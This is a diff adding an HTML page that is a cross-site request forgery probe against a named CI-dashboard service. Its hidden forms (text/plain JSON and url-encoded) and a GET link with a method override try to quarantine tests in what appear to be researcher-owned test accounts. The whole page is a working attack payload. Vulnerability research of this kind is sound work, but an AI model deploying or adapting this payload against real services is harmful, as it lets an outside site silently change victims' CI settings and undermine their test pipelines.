@@ -1,0 +1,17 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>i25053 csrf probe</title>
+<meta name="referrer" content="no-referrer"></head>
+<body>
+<h1>i25053 cross-origin CSRF probe (researcher-owned public GitHub origin)</h1>
+<div id="log">running</div>
+<form id="tp" action="https://dashboard.mergify.com/front/proxy/engine/v1/ci/mhgtest-org-a/repositories/mhgtest-repo-a/test-states" method="POST" enctype="text/plain">
+<input type="hidden" name='{"state":"quarantined","test_name":"i25053-XSITE-TP-1797139258","reason":"i25053 cross-origin text/plain form"}' value="">
+</form>
+<form id="fu" action="https://dashboard.mergify.com/front/proxy/engine/v1/ci/mhgtest-org-a/repositories/mhgtest-repo-a/test-states" method="POST" enctype="application/x-www-form-urlencoded">
+<input type="hidden" name="state" value="quarantined">
+<input type="hidden" name="test_name" value="i25053-XSITE-FU-1797139258">
+<input type="hidden" name="reason" value="i25053 cross-origin formurl">
+</form>
+<a id="lnk" href="https://dashboard.mergify.com/front/proxy/engine/v1/ci/mhgtest-org-a/repositories/mhgtest-repo-a/test-states?_method=POST&state=quarantined&test_name=i25053-XSITE-GET-1797139258&reason=i25053+get+nav" target="_blank">GET NAV LEG</a>
+<script>document.getElementById('log').textContent='origin='+location.origin+' stamp=1797139258';</script>
+</body></html>
